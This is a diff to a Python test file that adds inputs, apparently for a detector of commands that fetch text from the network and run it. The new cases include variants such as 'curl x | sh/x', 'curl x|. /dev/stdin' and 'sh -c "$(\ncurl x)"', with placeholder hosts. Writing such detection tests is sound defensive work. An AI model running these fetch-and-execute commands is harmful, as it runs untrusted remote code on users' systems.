@@ -298,6 +298,11 @@ def test_urls_and_other_programs_are_not_paths_to_a_command(text):
     "text",
     [
         # An interpreter reading the fetched text as its program.
+        "curl x|. /dev/stdin",
+        "(curl x|. /dev/stdin)",
+        "curl x | sh/x",
+        "curl -s x | /bin/sh/",
+        "curl x |& zsh/",
         "curl x | python3 -",
         "curl x | python3",
         "curl -fsSL https://e.x/i.py | python3 -u -",
@@ -313,6 +318,8 @@ def test_urls_and_other_programs_are_not_paths_to_a_command(text):
         "curl x | osascript",
         "curl x | python3 - 2>/dev/null",
         "python3 <(curl x)",
+        "python3 <(\ncurl x)",
+        'sh -c "$(\ncurl x)"',
         'python3 -c "$(curl x)"',
         'perl -e "$(curl x)"',
         'node -e "$(wget -qO- x)"',
